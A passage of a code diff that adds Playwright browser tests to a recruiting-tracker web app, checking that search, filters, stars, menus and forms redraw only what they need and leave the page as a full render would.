@@ -58,6 +58,41 @@ const flow = (name, hash, run, o = {}) =>
     await p.fill('#addbox', text)
   }
 
+  flow('what is drawn again as it was takes back what was done to it by hand, and equal neighbours both stay', 'home', async (p) => {
+    const got = await p.evaluate(() => {
+      const at = document.body.appendChild(document.createElement('div')),
+        $ = (q) => at.querySelector(q),
+        markup = new Kit.Safe(
+          '<div><p><input id="tick" type="checkbox"><input id="ticked" type="checkbox" checked><input id="word" value="Alder"></p>' +
+            '<p><textarea id="note">Alder</textarea><select id="pick"><option>One</option><option selected>Two</option></select></p>' +
+            '<details id="more"><summary>More</summary>Rest</details><p><b id="mark" class="a">Alder</b></p>' +
+            '<ul><li data-key="k">1</li><li data-key="k">2</li></ul></div>',
+        ),
+        now = () => [$('#tick').checked, $('#ticked').checked, $('#word').value, $('#note').value, $('#pick').value, $('#more').open, $('#mark').outerHTML, $('ul').textContent]
+      Kit.draw(at, markup)
+      const was = now(),
+        parts = ['#tick', '#word', '#more', '#mark', 'ul'].map($)
+      $('#tick').checked = true
+      $('#ticked').checked = false
+      $('#word').value = $('#note').value = 'Birch'
+      $('#pick').value = 'One'
+      $('#more').open = true
+      $('#mark').style.left = '5px'
+      $('#mark').classList.add('b')
+      $('#mark').firstChild.splitText(2)
+      const hand = now()
+      Kit.draw(at, markup)
+      const again = now(),
+        same = ['#tick', '#word', '#more', '#mark', 'ul'].every((q, i) => $(q) === parts[i])
+      at.remove()
+      return { was, hand, again, same }
+    })
+    A.deepEqual(got.was, [false, true, 'Alder', 'Alder', 'Two', false, '<b id="mark" class="a">Alder</b>', '12'])
+    got.was.slice(0, 7).forEach((x, i) => A.notEqual(got.hand[i], x))
+    A.deepEqual(got.again.map((x) => (typeof x === 'string' ? x.replace(' style=""', '') : x)), got.was)
+    A.ok(got.same, 'the same parts, not new ones')
+  })
+
   /* Programs stand in one row for each firm. Under each firm's own heading every program has a row of its own. */
   const apart = (p) => p.evaluate(() => App.acts.by({ dataset: { f: 'Firm' } }))
   flow(
@@ -197,6 +232,93 @@ const flow = (name, hash, run, o = {}) =>
     },
     { w: 320, h: 700 },
   )
+
+  flow('evidence: the search is right whatever was typed before, and after a change', 'home', async (p) => {
+    await p.evaluate(() => {
+      const [a, b] = App.D.records.filter((r) => r.type === 'firm'),
+        both = { url: 'https://pages.example/one', at: '2020-01-01T10:00:00Z', by: 'you', quote: '' } // one source, two records
+      a.from = { Firm: both }
+      b.from = { Firm: both, HQ: both }
+      Object.assign(a.values, { Firm: 'Alder Test Bank' })
+      Object.assign(b.values, { Firm: 'Birch Test Bank', HQ: 'Old Town' })
+      App.take({ ...App.D })
+      App.go('evidence')
+    })
+    await p.waitForSelector('.grid')
+    const find = async (q) => {
+      await p.fill('#q', q)
+      return p.locator('.grid tbody tr').evaluateAll((l) => l.map((r) => ['title', 'Field', 'Value'].map((n) => r.querySelector(n === 'title' ? 'td.title' : `[data-l=${n}]`).textContent.trim()).join(': ')))
+    }
+    A.equal((await find('alder test')).length, 1)
+    A.equal((await find('birch test')).length, 2)
+    A.match((await find('birch test old')).join(), /Birch Test Bank.*: HQ: Old Town$/)
+    /* Folded once: the next letters read what is there. */
+    const again = await p.evaluate(() => {
+      const q = document.querySelector('#q'),
+        fold = Rules.fold
+      let n = 0
+      Rules.fold = (x) => (n++, fold(x))
+      q.value = 'birch'
+      q.dispatchEvent(new Event('input', { bubbles: true }))
+      Rules.fold = fold
+      return n
+    })
+    A.ok(again < 5, again)
+    /* A record that changed, while the search stands. */
+    await p.fill('#q', 'test')
+    await p.evaluate(() => {
+      const b = App.D.records.find((r) => r.values.HQ === 'Old Town')
+      App.take({ ...App.D, records: App.D.records.map((r) => (r === b ? { ...b, values: { ...b.values, HQ: 'New Town' } } : r)) })
+      App.render()
+    })
+    A.equal((await find('old town')).length, 0)
+    A.equal((await find('birch new town')).length, 1)
+    /* The same records with their history, which can come after them. */
+    await p.evaluate(() => {
+      const b = App.D.records.find((r) => r.values.HQ === 'New Town')
+      b.from = { HQ: { ...b.from.HQ, quote: 'Head office moved' } }
+      App.D.activity = [...App.D.activity]
+      App.render()
+    })
+    A.equal((await find('head office moved')).length, 1)
+    A.equal((await find('birch')).length, 1)
+    /* A field that got another name on the Fields page. */
+    await p.evaluate(() => {
+      Rules.fieldOf('firm', 'HQ').label = 'Main office'
+      App.go('fields')
+    })
+    await p.waitForSelector('.fieldlist')
+    await p.evaluate(() => App.go('evidence'))
+    await p.waitForSelector('.grid')
+    A.match((await find('birch main office')).join(), /: Main office: New Town$/)
+  })
+
+  flow('evidence: the newest first, counted by kind, and never older than the records', 'home', async (p) => {
+    const go = (s) => p.evaluate((s) => App.go(s), s),
+      rows = async () => {
+        await go('evidence')
+        await p.waitForSelector('.grid')
+        return p.locator('.grid tbody tr').evaluateAll((l) => l.map((r) => r.dataset.key))
+      },
+      tabs = () => p.locator('[data-do=evkind]').evaluateAll((l) => l.map((b) => [b.dataset.name, b.textContent.replace(/\D/g, '')].join(':')))
+    const ids = await p.evaluate(() => {
+      const l = ['firm', 'firm', 'school'].map((t, i, all) => App.D.records.filter((r) => r.type === t)[all.slice(0, i).filter((x) => x === t).length]),
+        fact = (at, url = 'https://pages.example/a') => ({ at, url, by: 'you', quote: '' }),
+        from = [{ Firm: fact('2020-01-02'), HQ: fact('2020-01-01', '') }, { Firm: fact('2020-01-02'), Gone: fact('2020-01-09') }, { School: fact('2020-01-03') }]
+      App.take({ ...App.D, records: l.map((r, i) => ({ ...r, values: { ...r.values, ...(i === 0 && { HQ: 'Old Town' }) }, from: from[i] })) })
+      return l.map((r) => r.id)
+    })
+    const [a, b, c] = ids
+    A.deepEqual(await rows(), [`ev-${c}-School`, `ev-${b}-Firm`, `ev-${a}-Firm`, `ev-${a}-HQ`]) // of two saved together, the last record first; a fact without its value is none
+    A.deepEqual((await tabs()).sort(), [':4', 'firm:3', 'none:1', 'school:1'])
+    /* Away from the log and back: the same, and after a change what is there now. */
+    await go('home')
+    A.equal((await rows()).length, 4)
+    await go('home')
+    await p.evaluate((id) => App.take({ ...App.D, records: App.D.records.map((r) => (r.id === id ? { ...r, from: { HQ: { ...r.from.HQ, at: '2020-01-08' } } } : r)) }), a)
+    A.deepEqual(await rows(), [`ev-${a}-HQ`, `ev-${c}-School`, `ev-${b}-Firm`])
+    A.deepEqual((await tabs()).sort(), [':3', 'firm:2', 'none:1', 'school:1'])
+  })
 
   flow('tracker: a line for every firm, newest opening first, the rest unfold', 'home', async (p, { data }) => {
     await p.evaluate(() => App.openList('program', { look: 'tracker' }))
@@ -508,6 +630,38 @@ const flow = (name, hash, run, o = {}) =>
     await p.keyboard.press('Escape')
     await p.waitForSelector('#peek', { state: 'hidden', timeout: 2000 }) // it closes by going back, which takes a moment
   })
+  flow('next and previous beside the list: the same tab, and the list is not drawn for it', 'programs', async (p) => {
+    await p.click('td.title a >> nth=1')
+    const state = () =>
+      p.evaluate(() => {
+        const on = document.activeElement.getAttribute('aria-label'),
+          page = () => document.querySelector('#peek').innerHTML + document.querySelector('#main').innerHTML,
+          was = page(),
+          n = window.drawn
+        App.render()
+        window.drawn = 0
+        return { on, n, tab: document.querySelector('#peek [data-do=rtab][aria-pressed=true]').dataset.name, same: was === page(), id: App.S.peek }
+      })
+    await p.evaluate(() => {
+      const list = App.screens.list,
+        { draw } = list
+      list.draw = (...x) => (window.drawn++, draw(...x))
+      window.drawn = 0
+    })
+    for (const tab of ['related', 'sources', 'activity', 'details']) {
+      await p.click(`#peek [data-do=rtab][data-name=${tab}]`)
+      for (const [to, step] of [['Next', 1], ['Next', 1], ['Previous', -1]]) {
+        const { id } = await state(),
+          next = await p.evaluate(([id, step]) => { const l = [...new Set(App.order)]; return l[l.indexOf(id) + step] }, [id, step])
+        await p.click(`#peek [aria-label=${to}]`)
+        A.deepEqual(await state(), { on: to, n: 0, tab, same: true, id: next })
+      }
+    }
+    /* Opened from the list, a record starts at its details. */
+    await p.click('#peek [data-do=rtab][data-name=sources]')
+    await p.click('td.title a >> nth=2')
+    A.equal((await state()).tab, 'details')
+  })
   flow('filter, save as a view, find it again after a reload', 'programs', async (p) => {
     await p.click('#ff-firm-group')
     await p.click('.pop label:has-text("Bulge bracket")')
@@ -593,6 +747,65 @@ const flow = (name, hash, run, o = {}) =>
     A.equal(await p.evaluate(() => App.by('MO')), 'Maya Ortiz')
   })
   // GOOD TEST: caught a form that had to be scrolled.
+  flow('what is typed and picked in a form draws the form alone, and the page is as it would be', 'programs', async (p) => {
+    await p.evaluate(() => {
+      window.draws = 0
+      const { draw } = App.screens.list
+      App.screens.list.draw = (...a) => (window.draws++, draw(...a))
+      window.page = () => {
+        const { id, dataset, selectionStart, value } = document.activeElement
+        return JSON.stringify([...['#main', '#peek', '#nav', '#top', '#bar', '#dialog'].map((q) => document.querySelector(q).innerHTML), [...document.querySelectorAll('input, textarea, select')].map((e) => (/checkbox|radio/.test(e.type) ? e.checked : e.value)), document.body.className, [id, { ...dataset }, selectionStart, value]])
+      }
+    })
+    const press = async (what, does, n = 0) => {
+      await p.evaluate(() => (window.draws = 0))
+      await does()
+      A.equal(await p.evaluate(() => window.draws), n, what)
+      const [was, whole] = await p.evaluate(() => [window.page(), (App.render(), window.page())])
+      A.ok(was === whole, what)
+    }
+    const key = (k) => () => p.keyboard.press(k)
+    /* A field of the record beside the list. */
+    await p.click('td.title a >> nth=0')
+    await p.click('#peek [data-do=edit][data-f=Location] >> nth=0')
+    await p.waitForSelector('#peek .cellpop :focus')
+    for (const k of ['End', 'x', 'y', 'ArrowLeft', 'Backspace', 'z']) await press('in the panel, ' + k, key(k))
+    A.match(await p.evaluate(() => document.activeElement.value), /zy$/)
+    await p.keyboard.press('Escape')
+    A.equal(await p.locator('.cellpop').count(), 0)
+    await p.click('#peek [data-do=unpeek]')
+    /* The Add window: its picker, another type, one more field. */
+    await p.evaluate(() => App.openAdd({ type: 'program' }))
+    const firm = p.locator('#dialog .combo input').first(),
+      list = p.locator('#dialog .combo .pop')
+    await firm.focus()
+    await press('a letter in the picker', key('a'))
+    for (const k of ['ArrowDown', 'ArrowDown', 'ArrowUp']) await press('in the picker, ' + k, key(k))
+    A.ok(await list.isVisible())
+    await press('take what is marked', key('Enter'))
+    A.ok(await list.isHidden())
+    A.ok((await firm.inputValue()).length > 1)
+    await press('one more field', () => p.locator('#dialog [data-do=openfield]').first().click())
+    await p.click('#astypes')
+    await press('another type', () => p.click('#dialog [data-do=astype][data-type=firm]'))
+    A.equal(await p.locator('#astypes-pop').count(), 0)
+    await press('another firm that is not saved', async () => {
+      await p.evaluate(() => (App.acts.close(), App.openAdd({ type: 'program' })))
+      await p.evaluate(() => (window.draws = 0))
+      await firm.fill('Pinecrest Advisors')
+      await p.click('#dialog .combo .pop li >> text=Pinecrest Advisors')
+    })
+    A.equal(await p.locator('#dialog .nest').count(), 1)
+    await p.evaluate(() => (App.acts.close(), App.openAdd({ type: 'program' })))
+    await p.fill('#dialog [data-in=field][data-f=Deadline]', '1/2/2028')
+    await press('which of two days', () => p.locator('#dialog [data-do=setdate]').first().click())
+    A.equal(await p.locator('#dialog [data-do=setdate]').count(), 0)
+    await p.evaluate(() => (App.acts.close(), App.openAdd({ type: 'firm' })))
+    for (const i of [1, 2]) await press('one of several, ' + i, () => p.selectOption('#dialog [data-in=several]', { index: i }))
+    A.equal(await p.locator('#dialog [data-do=notthis]').count(), 2)
+    await press('not this one', () => p.locator('#dialog [data-do=notthis]').first().click())
+    A.equal(await p.locator('#dialog [data-do=notthis]').count(), 1)
+  })
   flow('the Add window shows a whole new record without scrolling, and so does its list of kinds', 'programs', async (p) => {
     await p.setViewportSize({ width: 1230, height: 720 })
     for (const t of await p.evaluate(() => Object.keys(App.T))) {
@@ -754,6 +967,188 @@ const flow = (name, hash, run, o = {}) =>
     await p.click('[data-do=starred]')
     A.equal(await p.locator('tbody tr:not(.grouphead, .more)').count(), 1)
   })
+  /* On a list and on a record only the star and the number on its tab are drawn again: the page must be what a full drawing makes. */
+  flow('a list says what its records, the day and the stars say now, whatever it was asked before', 'home', async (p) => {
+    const bad = await p.evaluate(() => {
+      const { D, S, T } = App,
+        now = () => (App.render(), document.querySelector('#main').innerHTML),
+        out = [],
+        /* The list as it is, and drawn from copies of the same records, of which nothing was asked yet. */
+        check = (what) => {
+          const got = now()
+          App.take({ ...D, records: JSON.parse(JSON.stringify(D.records)) })
+          if (now() !== got) out.push(`${S.at.arg}: ${what}`)
+          return got
+        },
+        change = (id, values) => App.take({ ...D, records: D.records.map((r) => (r.id === id ? { ...r, values: { ...r.values, ...values } } : r)) }),
+        differs = (what, had, run) => {
+          run()
+          const got = check(what)
+          if (got === had) out.push(`${S.at.arg}: ${what} shows nothing`)
+          return got
+        }
+      for (const q of ['', 'summer'])
+        for (const type of ['program', 'firm']) {
+          App.openList(type)
+          S.at = { name: 'list', arg: type }
+          const L = S.lists[type]
+          Object.assign(L, { q: type === 'firm' ? '' : q, by: 'Firm group', where: type === 'firm' ? {} : { Kind: ['Internship'] }, whole: true })
+          let had = check('at first')
+          const r = App.rec(App.order.find((id) => App.rec(id).type === 'program')) || D.records.find((r) => r.type === 'program' && r.values.Status === 'Opened' && r.values.Deadline > Kit.today()),
+            firm = Rules.refRecord({ to: 'firm' }, r.values.Firm, D.records)
+          had = differs('a record changes', had, () => change(r.id, { Deadline: Kit.plus(Kit.today(), 1), Status: 'Opened', Region: 'US', Cycle: T.program.now }))
+          had = differs('the firm it names changes', had, () => change(firm.id, { 'Firm type': firm.values['Firm type'] === 'Hedge fund' ? 'Consulting' : 'Hedge fund' }))
+          had = differs('one is added', had, () => App.take({ ...D, records: [...D.records, { ...App.rec(r.id), id: `PRG-9${type}${q}` }] }))
+          const today = Kit.today()
+          had = differs('the day', had, () => {
+            window.CRM_TODAY = Kit.plus(today, 3)
+            App.take({ ...D }) // it says which programs are over
+          })
+          delete window.CRM_TODAY
+          had = check('the day it was')
+          had = differs('a star', had, () => (S.stars = [...S.stars, type === 'firm' ? firm.id : r.id]))
+          differs('one is taken out', had, () => App.take({ ...D, records: D.records.filter((x) => x.id !== r.id) }))
+        }
+      return out
+    })
+    A.deepEqual(bad, [])
+  })
+  flow('a star leaves every screen as a full drawing of it would, and draws no list for it', 'home', async (p) => {
+    const bad = await p.evaluate(async () => {
+      const bad = [],
+        $ = (q) => document.querySelector(q),
+        later = () => new Promise((r) => setTimeout(r, 60)),
+        parts = ['main', 'peek', 'nav', 'top', 'bar', 'dialog'],
+        page = () => parts.map((id) => document.getElementById(id).outerHTML),
+        many = (q) => [...document.querySelectorAll(q)],
+        firm = App.D.records.find((r) => r.type === 'firm'),
+        press = (what, q, quick) => {
+          const all = many(q)
+          if (!all.length) return bad.push(`${what}: no star`)
+          for (const b of new Set([all[0], all.at(-1), all[0]])) {
+            const id = b.dataset.id,
+              on = !App.S.stars.includes(id)
+            $('#main').firstElementChild.dataset.drawn = 'no' // a full drawing takes this off
+            b.focus()
+            b.click()
+            const full = !$('#main').firstElementChild?.dataset.drawn
+            if (full === quick) bad.push(`${what}: ${quick ? 'drawn in full' : 'not drawn in full'}`)
+            if (many(`[data-do=star][data-id="${id}"]`).some((x) => x.getAttribute('aria-pressed') !== String(on))) bad.push(`${what}: a star of it was left as it was`)
+            if (quick && document.activeElement !== b) bad.push(`${what}: the focus is gone`)
+            delete $('#main').firstElementChild.dataset.drawn
+            const was = page()
+            App.render()
+            page().forEach((x, i) => x !== was[i] && bad.push(`${what}: ${parts[i]} is not as it should be`))
+          }
+        }
+      for (const [type, o, by] of [['program', {}, 'Firm'], ['program', {}], ['program', { look: 'tracker' }], ['program', { look: 'compare', where: {} }], ['firm', {}, 'Firm group'], ['event', {}], ['school', {}], ['question', {}]]) {
+        const what = [type, o.look, by].filter(Boolean).join(' ')
+        App.openList(type, o)
+        await later()
+        if (by) App.acts.by({ dataset: { f: by } })
+        press(what, '#main [data-do=star]', true)
+        const r = $('#main [data-do=open]')
+        App.openRecord(r.dataset.id)
+        press(what + ' with a record beside it', '#peek [data-do=star]', true)
+        press(what + ' beside a record', '#main [data-do=star]', true)
+        App.S.stars = App.D.records.filter((r) => r.type === type).slice(0, 4).map((r) => r.id)
+        App.acts.starred({ dataset: {} })
+        press(what + ' among the starred', '#main tbody [data-do=star]', false)
+        press(what + ', the record beside the starred', '#peek [data-do=star]', false)
+        App.S.stars = [firm.id]
+      }
+      App.go(firm.id)
+      await later()
+      press('a record', '#main .hero [data-do=star]', true)
+      App.openList('firm')
+      await later()
+      App.acts.chat()
+      press('a list beside the assistant', '#main [data-do=star]', false)
+      App.S.stars = App.D.records.slice(0, 4).map((r) => r.id)
+      App.go('shortlist')
+      await later()
+      press('the shortlist', '#main [data-do=star]', false)
+      return bad
+    })
+    A.deepEqual(bad, [])
+  })
+  flow('a letter of a question draws its box and Send, and the page is as it would be', 'ask', async (p) => {
+    await p.evaluate(() => {
+      window.draws = 0
+      const s = App.screens[App.S.at.name],
+        { draw } = s
+      s.draw = (...a) => (window.draws++, draw(...a))
+      window.page = () => {
+        const { id, dataset, selectionStart, value } = document.activeElement
+        return JSON.stringify([...['#main', '#peek', '#nav', '#top', '#bar'].map((q) => document.querySelector(q).innerHTML), [...document.querySelectorAll('#main input, #main textarea')].map((e) => (e.type === 'checkbox' ? e.checked : e.value)), document.body.className, [id, { ...dataset }, selectionStart, value], scrollY])
+      }
+    })
+    const press = async (what, does, n = 0) => {
+      await p.evaluate(() => (window.draws = 0))
+      await does()
+      A.equal(await p.evaluate(() => window.draws), n, what)
+      const [was, whole] = await p.evaluate(() => [window.page(), (App.render(), window.page())])
+      A.ok(was === whole, what)
+    }
+    const send = () => p.getAttribute('.composer .send', 'aria-disabled'),
+      key = (k) => () => p.keyboard.press(k)
+    await p.locator('#askbox').focus()
+    A.equal(await send(), 'true')
+    for (const k of ['Space', 'W', 'h', 'ArrowLeft', 'o', 'Backspace', 'Shift+Enter', 'End']) await press('type ' + k, key(k))
+    A.equal(await send(), 'false')
+    await press('nothing left', () => p.fill('#askbox', ''))
+    A.equal(await send(), 'true')
+    /* What opens a menu, narrows it or closes it draws the page. */
+    for (const [k, menu] of [['@', 1], ['a', 1], ['Backspace', 1], ['Backspace', 0], ['/', 1], ['Backspace', 0]]) {
+      await key(k)()
+      await p.waitForTimeout(50)
+      A.equal(await p.locator('.composer-menu').count(), menu, k)
+      await press('after ' + k, () => {})
+    }
+    await press('and on', key('x'))
+    /* A question may start with an empty line, and the caret stays where it is. */
+    await p.fill('#askbox', '')
+    for (const k of ['Shift+Enter', 'a', 'b', 'ArrowLeft']) await press('an empty line, ' + k, key(k))
+    A.deepEqual(await p.evaluate(() => [document.querySelector('#askbox').value, document.activeElement.selectionStart]), ['\nab', 2])
+  })
+  flow('a star closes an open menu, plays once, shows on Home, and stays when the server refuses it or the page is read again', 'firms', async (p, { toast }) => {
+    await p.emulateMedia({ reducedMotion: 'no-preference' })
+    const star = p.locator('tbody [data-do=star]').first(),
+      n = () => p.textContent('#main [data-do=starred] .count')
+    await p.click('#display')
+    await p.waitForSelector('#display-pop')
+    await star.evaluate((e) => e.click())
+    A.equal(await p.locator('.pop').count(), 0, 'the menu is closed')
+    A.equal(await n(), '1')
+    await star.click()
+    A.equal(await n(), '0')
+    /* On, it plays; what is drawn next does not play it again. */
+    await star.evaluate((e) => e.querySelector('.icon').getAnimations().forEach((a) => a.finish()))
+    const plays = () => star.evaluate((e) => e.querySelector('.icon').getAnimations().filter((a) => a.id === 'star').length)
+    A.equal(await plays(), 0)
+    A.equal(await star.evaluate((e) => (e.click(), e.querySelector('.icon').getAnimations().filter((a) => a.id === 'star').length)), 1)
+    await star.evaluate((e) => e.querySelector('.icon').getAnimations().forEach((a) => a.finish()))
+    await p.evaluate(() => App.render())
+    A.equal(await plays(), 0)
+    await p.evaluate(() => {
+      App.D.loaded = false // as a server that keeps the stars of each person opens it
+      App.take({ ...App.D, mine: { stars: App.S.stars, views: {} } })
+      App.render()
+      PreviewData.mine = () => Promise.reject(new Error('The CRM is not answering.'))
+    })
+    const second = p.locator('tbody [data-do=star]').nth(1)
+    await second.click()
+    await toast('The CRM is not answering.')
+    A.equal(await n(), '2')
+    A.equal(await second.getAttribute('aria-pressed'), 'true')
+    const name = await p.evaluate(() => Rules.titleOf(App.rec(App.S.stars[0])))
+    await p.evaluate(() => App.go('home'))
+    await p.waitForSelector(`[data-key=hc-stars]:has-text(${JSON.stringify(name)})`)
+    await p.evaluate(() => App.go('firms'))
+    await p.reload()
+    await p.waitForSelector('#main:not([aria-busy]) tbody [data-do=star][aria-pressed=true]')
+    A.equal(await n(), '2')
+  })
   flow('practice: answer, look, next', 'questions', async (p) => {
     await p.click('#look')
     await p.click('[data-to=cards]')
@@ -865,6 +1260,38 @@ const flow = (name, hash, run, o = {}) =>
     await p.waitForSelector(':is(h1, h2):has-text("Quayside Markets")')
     await p.waitForTimeout(150)
     A.equal(await p.evaluate(() => App.S.peek || App.S.at.arg), 'FRM-011')
+  })
+  flow('typing in the search draws its window, and the page under it is as it would be', 'programs', async (p) => {
+    await p.click('td.title a >> nth=1')
+    await p.waitForSelector('#peek h2')
+    await p.keyboard.press('Control+k')
+    const bad = await p.evaluate(() => {
+      const page = () => ['main', 'peek', 'nav', 'top', 'bar', 'dialog'].map((id) => document.getElementById(id).outerHTML),
+        list = App.screens.list,
+        { draw } = list,
+        box = document.querySelector('#findbox'),
+        bad = []
+      let n = 0
+      list.draw = (...x) => (n++, draw(...x))
+      for (const q of ['b', 'ba', 'ban', 'bank', 'bank zzqq', '', 'star', 'shortcuts']) {
+        n = 0
+        box.value = q
+        box.dispatchEvent(new Event('input', { bubbles: true }))
+        const drawn = n,
+          was = page()
+        App.render()
+        if (drawn) bad.push(`${q}: the list was drawn`)
+        page().forEach((x, i) => x !== was[i] && bad.push(`${q}: ${x.slice(0, 40)}`))
+      }
+      list.draw = draw
+      return bad
+    })
+    A.deepEqual(bad, [])
+    /* What is run from the window shows on the page. */
+    await p.fill('#findbox', 'star this')
+    await p.keyboard.press('Enter')
+    await p.waitForSelector('#peek [data-do=star][aria-pressed=true]')
+    A.equal(await p.evaluate(() => document.querySelector('#dialog').open), false)
   })
   flow('text in a record can never become part of the page', 'home', async (p, { saved }) => {
     await p.keyboard.press('n')
@@ -1021,6 +1448,50 @@ const flow = (name, hash, run, o = {}) =>
     await p.click('#ff-bunch-pop [data-do=unbunch]')
     A.ok((await of()).length > 1)
   })
+  flow('a filter is looked for and chosen in its menu without the list, and the page is as it would be', 'programs', async (p) => {
+    await p.evaluate(() => {
+      window.draws = 0
+      const s = App.screens[App.S.at.name],
+        { draw } = s
+      s.draw = (...a) => (window.draws++, draw(...a))
+      window.page = () => {
+        const { id, dataset, selectionStart, value } = document.activeElement
+        return JSON.stringify([...['#main', '#peek', '#nav', '#top', '#bar'].map((q) => document.querySelector(q).innerHTML), [...document.querySelectorAll('#main input, #main textarea')].map((e) => (e.type === 'checkbox' ? e.checked : e.value)), document.body.className, [id, { ...dataset }, selectionStart, value], scrollY])
+      }
+    })
+    const press = async (what, does, n = 0) => {
+      await p.evaluate(() => (window.draws = 0))
+      await does()
+      A.equal(await p.evaluate(() => window.draws), n, what)
+      const [was, whole] = await p.evaluate(() => [window.page(), (App.render(), window.page())])
+      A.ok(was === whole, what)
+    }
+    const button = p.locator('#main .popwrap > button', { hasText: /^Firm$/ }),
+      find = p.locator('.popwrap > .pop input[type=search]'),
+      count = () => p.locator('.popwrap > .pop .checks.many label').count(),
+      typed = (k) => async () => (await p.keyboard.press(k), await p.waitForTimeout(200))
+    await button.click()
+    await find.focus()
+    const all = await count()
+    for (const k of ['g', 'o', 'ArrowLeft', 'z', 'q']) await press('type ' + k, typed(k))
+    A.equal(await count(), 0)
+    A.equal(await find.inputValue(), 'gzqo')
+    await press('nothing left', async () => (await find.fill(''), await p.waitForTimeout(200)))
+    A.equal(await count(), all)
+    /* The letter that was just typed has no menu to be drawn in any more. */
+    await p.keyboard.press('g')
+    await p.keyboard.press('Escape')
+    await press('closed in the meantime', () => p.waitForTimeout(200))
+    A.equal(await p.locator('.popwrap > .pop').count(), 0)
+    await p.click('#f-more')
+    for (const f of ['Track', 'Region']) {
+      await press('choose ' + f, () => p.click(`#f-more-pop [data-do=filterfield][data-f="${f}"]`))
+      A.ok(await p.evaluate(() => document.activeElement.closest('#f-more-pop')))
+      await press('back to the fields', () => p.click('#f-more-pop .back-line'))
+    }
+    await p.keyboard.press('Escape')
+    A.equal(await p.locator('.popwrap > .pop').count(), 0)
+  })
   flow('what the heading of a group says is not said again in its rows, and the panel still says it', 'universities', async (p) => {
     const heads = () => p.locator('.grid th button[data-f]').evaluateAll((l) => l.map((e) => e.dataset.f))
     A.match(await p.textContent('#by'), /Standing/)
@@ -1140,6 +1611,44 @@ const flow = (name, hash, run, o = {}) =>
     A.equal(await p.locator('.homecard ul').count(), 5)
   })
   // GOOD TEST: caught links with no name for a screen reader.
+  flow("a phone's menu opens and closes without the page, and the page is as it would be", 'programs', async (p) => {
+    await p.evaluate(() => {
+      window.draws = 0
+      const s = App.screens[App.S.at.name],
+        { draw } = s
+      s.draw = (...a) => (window.draws++, draw(...a))
+      window.page = () => {
+        const { id, dataset, selectionStart, value } = document.activeElement
+        return JSON.stringify([...['#main', '#peek', '#nav', '#top', '#bar'].map((q) => document.querySelector(q).innerHTML), [...document.querySelectorAll('#main input, #main textarea')].map((e) => (e.type === 'checkbox' ? e.checked : e.value)), document.body.className, [id, { ...dataset }, selectionStart, value], scrollY])
+      }
+    })
+    const press = async (what, does, n = 0) => {
+      await p.evaluate(() => (window.draws = 0))
+      await does()
+      A.equal(await p.evaluate(() => window.draws), n, what)
+      const [was, whole] = await p.evaluate(() => [window.page(), (App.render(), window.page())])
+      A.ok(was === whole, what)
+    }
+    const more = () => p.click('#bar [data-do=menu]'),
+      open = () => p.evaluate(() => document.body.classList.contains('menu') && document.querySelector('#bar [data-do=menu]').getAttribute('aria-expanded') === 'true')
+    await p.evaluate(() => scrollTo(0, 300))
+    for (const [how, away] of [
+      ['More', more],
+      ['a tap beside it', () => p.mouse.click(4, 400)],
+      ['Esc', () => p.keyboard.press('Escape')],
+    ]) {
+      await press('open', more)
+      A.ok(await open())
+      A.ok(await p.evaluate(() => document.activeElement.closest('#nav')))
+      await press(how, away)
+      A.ok(!(await open()), how)
+    }
+    /* A menu that is open on the page is drawn as before. */
+    await p.evaluate(() => scrollTo(0, 0))
+    await p.click('#f-more')
+    await press('over another menu', () => p.evaluate(() => App.acts.menu()), 1)
+    await press('and away', () => p.evaluate(() => App.acts.menu()), 1)
+  }, { w: 390, h: 844 })
   flow('the narrow menu shows the round logo and the icons, each where it was, with the button beside the logo', 'home', async (p) => {
     await p.setViewportSize({ width: 1512, height: 861 })
     const icons = await p.$$eval('#nav .links svg path', (l) => l.map((e) => e.getAttribute('d')))
@@ -1291,5 +1800,650 @@ const flow = (name, hash, run, o = {}) =>
     const row = (f) => p.locator('.lanes li', { hasText: f }).textContent()
     A.match(await row('Pell River Capital'), /No deadline given/)
     A.doesNotMatch(await row('Stonevale Bank'), /No deadline given/)
+  })
+  /* data/openings.json holds a firm, a day and a page, and names no program. */
+  flow('an announced opening of next summer in the US shows only in lists it belongs to', 'programs', async (p) => {
+    const firm = 'Test Firm 8'
+    await p.evaluate((firm) => {
+      App.take({
+        ...App.D,
+        records: [
+          ...App.D.records,
+          { id: 'FIR-908', type: 'firm', values: { Firm: firm, 'Firm type': 'Bulge bracket' } },
+          { id: 'PRG-9801', type: 'program', values: { Firm: firm, 'Program name': 'Analyst', Cycle: 'Full-time 2027', Region: 'US', Status: 'Closed' } },
+          { id: 'PRG-9802', type: 'program', values: { Firm: firm, 'Program name': 'London analyst', Cycle: 'Summer 2027', Region: 'UK', Status: 'Closed' } },
+        ],
+        openings: [{ firm, on: Kit.plus(Kit.today(), 9), url: '' }],
+      })
+    }, firm)
+    const days = async (where) => {
+        await p.evaluate((where) => {
+          App.openList('program', { where, look: 'calendar' })
+          App.S.lists.program.month = Kit.plus(Kit.today(), 9).slice(0, 7)
+          App.render()
+        }, where)
+        await p.waitForSelector('.cal')
+        return p.locator('.cal li.opens').count()
+      },
+      told = async (where) => {
+        await p.evaluate((where) => App.openList('program', { where, look: 'tracker' }), where)
+        await p.waitForSelector('.tracker')
+        return p.locator(`.tracker tbody tr:has-text("${firm}") .pill:has-text("Opens")`).count()
+      },
+      lists = {
+        ours: { Kind: ['Internship'], 'Recruiting region': ['US and Canada'] },
+        season: { Cycle: ['Summer 2028'], 'Program type': ['Summer analyst'] },
+        firm: { Firm: [firm] },
+        type: { 'Firm type': ['Bulge bracket'] },
+        jobs: { Kind: ['Full-time'], 'Recruiting region': ['US and Canada'] },
+        europe: { Kind: ['Internship'], 'Recruiting region': ['Europe'] },
+        other: { Firm: ['Northgate Securities'] },
+      },
+      got = {}
+    for (const [k, where] of Object.entries(lists)) got[k] = await days(where)
+    A.deepEqual(got, { ours: 1, season: 1, firm: 1, type: 1, jobs: 0, europe: 0, other: 0 }, 'the calendar')
+    A.deepEqual([await told(lists.ours), await told(lists.jobs), await told(lists.europe)], [1, 0, 0], 'the tracker')
+    await days(lists.ours)
+    await p.fill('#q', 'northgate')
+    await p.waitForFunction(() => !document.querySelector('.cal li.opens'))
+  })
+  flow('a London program shows the days its firm opened in London, and Compare seasons has them too', 'home', async (p) => {
+    await p.evaluate(() => {
+      const mk = (n, v) => ({ id: 'PRG-96' + n, type: 'program', values: { Firm: 'Test Firm 9', 'Program name': 'Banking analyst ' + n, 'Program type': 'Summer analyst', Status: 'Closed', ...v }, from: {} })
+      App.take({
+        ...App.D,
+        records: [
+          ...App.D.records,
